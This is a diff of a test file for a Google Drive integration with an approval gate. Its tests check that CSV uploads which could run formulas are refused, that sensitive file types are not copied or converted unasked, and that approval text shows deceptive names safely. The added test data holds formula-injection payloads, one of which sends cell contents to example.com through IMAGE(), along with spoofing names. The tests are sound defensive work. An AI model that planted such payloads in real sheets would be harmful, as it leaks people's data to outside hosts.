@@ -23,6 +23,7 @@ import { served } from "./harness.ts";
 
 const SHEET = "application/vnd.google-apps.spreadsheet";
 const FOLDER = "application/vnd.google-apps.folder";
+const FORM = "application/vnd.google-apps.form";
 /** The bytes of "new". */
 const NEW = "bmV3";
 const REPORT = {
@@ -117,7 +118,8 @@ test("a new version is refused by upload, and nothing is made of it", async () =
 });
 
 test.each([
-  ["text/csv", "a;b\n1;-5\n+41 44 123 45 67;Rent (December)"],
+  ["text/csv", "a;b\n1;-5\n2;Rent (December)"],
+  ["text/csv", "+41 44 123 45 67;Ada (work)"],
   ["text/csv; charset=utf-8", "name,sum\nx,=B2+B3"],
   ["text/tab-separated-values", "a\tb (c)"],
 ])("a table without a function becomes a Sheet: %s %s", (type, text) => {
@@ -130,6 +132,11 @@ test.each([
   ["text/csv", "a\n+IMAGE(B1)"],
   ["text/csv", "a\n-1*IMAGE(B1)"],
   ["text/csv", "a, @IMAGE(B1)"],
+  ["text/csv", '"+5\n*IMAGE(""https://example.com/?x=""&B1)"'],
+  ["text/csv", '"+1\t*IMPORTXML(B1,B2)"'],
+  ["text/csv", 'x", "+5\n+IMAGE(A1)"'],
+  ["text/csv", '"+5"&IMAGE(A1)'],
+  ["text/csv", "a:+IMAGE(A1)"],
   ["text/csv", "a\n\uFF1DIMAGE\uFF08B1\uFF09"],
   ["text/csv; charset=utf-16", "a"],
   ["text/csv; charset=utf-7", "+AD0-IMAGE+ACg-B1)"],
@@ -149,27 +156,63 @@ const table = (text: string) =>
     name: "table",
   });
 
-test("an upload is made a Google Sheet only when it can run nothing", async () => {
+test("an upload that may run a function is not made a Google Sheet", async () => {
   const { run, sent } = drive();
   const refused = await run(table("=IMAGE(A1)"));
   assert.ok(refused._tag === "Failure");
   assert.equal(refusedWith(refused.failure)?.status, 403);
   assert.deepEqual(sent, []);
+});
+
+test("a table that can run nothing is made one, read as the UTF-8 it was read as here", async () => {
+  const { run, sent } = drive();
   const done = await run(table("a,b\n1,2"));
   assert.equal(done._tag, "Success");
   assert.equal(sent.length, 1);
+  assert.match(
+    Buffer.from(sent[0]?.body_base64 ?? "", "base64").toString(),
+    /Content-Type: text\/csv; charset=utf-8/u
+  );
 });
 
-test.each([SHEET, "application/vnd.google-apps.shortcut"])(
-  "a file of type %s is not copied without asking",
-  async (mimeType) => {
-    const { run, sent } = drive(["budget", { mimeType, parents: ["mine"] }]);
-    const refused = await run(call(copyFile, { id: "budget" }));
+test.each([SHEET, FORM, "Application/vnd.google-apps.script+json"])(
+  "bytes are not said to be %s, which Drive would convert",
+  async (content_type) => {
+    const { run, sent } = drive();
+    const refused = await run(
+      call(uploadFile, { base64: NEW, content_type, name: "x" })
+    );
     assert.ok(refused._tag === "Failure");
-    assert.equal(refusedWith(refused.failure)?.status, 403);
-    assert.deepEqual(written(sent), []);
+    assert.equal(refusedWith(refused.failure)?.status, 400);
+    assert.deepEqual(sent, []);
   }
 );
+
+test("a Google file neither gives nor gets bytes", async () => {
+  const { run, sent } = drive();
+  for (const input of [
+    { file: BUDGET, from: FROM },
+    { file: REPORT, from: BUDGET },
+  ]) {
+    // oxlint-disable-next-line no-await-in-loop -- one stand-in, in order.
+    const refused = await run(call(replaceFile, input, fromSession));
+    assert.equal(refused._tag, "Failure");
+  }
+  assert.deepEqual(sent, []);
+});
+
+test.each([
+  SHEET,
+  "application/vnd.google-apps.shortcut",
+  "application/vnd.google-apps.script",
+  "application/vnd.google-apps.anything-new",
+])("a file of type %s is not copied without asking", async (mimeType) => {
+  const { run, sent } = drive(["budget", { mimeType, parents: ["mine"] }]);
+  const refused = await run(call(copyFile, { id: "budget" }));
+  assert.ok(refused._tag === "Failure");
+  assert.equal(refusedWith(refused.failure)?.status, 403);
+  assert.deepEqual(written(sent), []);
+});
 
 test("neither runs before the person approved exactly that call", async () => {
   gate.clear();
@@ -301,15 +344,16 @@ test("the person reads which file gets which content", async () => {
 test("the person reads what is copied where, and what comes along", async () => {
   assert.equal(
     await copyLine(COPY),
-    'Google Drive: copy "Budget" (a Google Sheet) into "Team", for everyone that folder is shared with; if it collects a form\'s answers, the form is copied too'
+    'Google Drive: copy "Budget" (a Google Sheet, with the form it collects answers from, if any) into "Team", for everyone in that folder'
   );
   assert.equal(
     await copyLine({
       convert_to: "spreadsheet",
       file: { ...REPORT, mime_type: "text/csv", name: "table.csv", size: "12" },
       folder: TEAM,
+      new_name: "Prices",
     }),
-    'Google Drive: copy "table.csv" ("text/csv", 12 bytes) into "Team", for everyone that folder is shared with, as a Google Sheet; its formulas may fetch addresses'
+    'Google Drive: copy "table.csv" ("text/csv", 12 bytes, made a Google Sheet whose formulas may fetch addresses) as "Prices" into "Team", for everyone in that folder'
   );
 });
 
@@ -326,16 +370,18 @@ test("long and odd names keep both ends, and the line stays whole", async () => 
       convert_to: "spreadsheet",
       file: long,
       folder: { id: "team", name },
+      new_name: name,
     }),
   ];
   for (const line of lines) {
-    assert.match(line, /"a+…a*\\u202e\\u3164\.pdf"/u);
+    assert.match(line, /"a+…\\u3164\.pdf"/u);
     assert.doesNotMatch(line, /[\u202E\u3164]/u);
   }
   const [replaced = "", copied = ""] = lines.map((line) =>
     line.slice(0, GATE_CUTS)
   );
   // Both names, whole, before the cut.
-  assert.match(replaced, /\.pdf" with "a+…a*\\u202e\\u3164\.pdf"/u);
-  assert.match(copied, /\.pdf" \(.*into "a+…a*\\u202e\\u3164\.pdf"/u);
+  assert.match(replaced, /\.pdf" with "a+…\\u3164\.pdf"/u);
+  assert.match(copied, /formulas may fetch addresses\) as "a+…/u);
+  assert.match(copied, /\.pdf" into "a+…\\u3164\.pdf"/u);
 });
